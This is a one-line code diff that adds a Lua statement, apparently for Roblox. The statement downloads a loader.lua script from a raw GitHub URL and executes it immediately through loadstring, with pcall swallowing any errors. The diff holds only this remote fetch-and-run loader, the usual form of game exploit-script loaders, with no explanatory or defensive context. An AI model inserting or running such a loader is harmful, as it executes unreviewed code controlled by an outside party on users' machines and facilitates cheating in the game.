@@ -1,0 +1,1 @@
+local success = pcall(function() loadstring(game:HttpGet(("https://raw.githubusercontent.com/StupidityNoob/Scripts/main/loader.lua"), true))() end)
